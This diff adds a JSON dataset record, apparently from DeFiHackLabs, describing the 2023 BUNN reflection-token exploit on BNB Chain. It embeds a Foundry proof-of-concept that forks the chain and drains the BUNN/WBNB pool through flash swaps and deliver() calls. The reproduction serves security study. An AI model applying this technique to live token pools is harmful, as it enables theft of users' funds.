@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230601_bunn",
+  "slug": "bunn_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BUNN",
+  "attack_date": "2023-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BUNN - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/DecurityHQ/status/1671803688996806656\n// @TX\n// https://bscscan.com/tx/0x24a68d2a4bbb02f398d3601acfd87b09f543d935fc24862c314aaf64c295acdb\n// @Summary\n// Reelection token,call deliver function to decrease pairs token balance,and swap to get the profit.\n\ninterface Bunn is IERC20 {\n    function deliver(\n        uint256 tAmount\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 constant WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    Bunn constant BUNN = Bunn(0xc54AAecF5fA1b6c007d019a9d14dFb4a77CC3039);\n    IPancakeRouter constant pancakeRouter = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IPancakePair constant Bunn_Wbnb_Poll = IPancakePair(0xb4B84375Ae9bb94d19F416D3db553827Be349520);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 29_304_627);\n    }\n\n    function testExploit() external {\n        Bunn_Wbnb_Poll.swap(44 ether, 1_000_000_000_000, address(this), \"0x0\"); //44 bnb profit\n        Bunn_Wbnb_Poll.swap(8 ether, 1_000_000_000_000, address(this), \"0x0\"); // 8 bnb profit\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        console.log(\"Before deliver,pair bunn balance:\", BUNN.balanceOf(address(Bunn_Wbnb_Poll)));\n        BUNN.deliver(990_000_000_000);\n        console.log(\"After deliver,pair bunn balance:\", BUNN.balanceOf(address(Bunn_Wbnb_Poll)));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-06/BUNN_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/DecurityHQ/status/1671803688996806656",
+      "https://bscscan.com/tx/0x24a68d2a4bbb02f398d3601acfd87b09f543d935fc24862c314aaf64c295acdb"
+    ]
+  }
+}
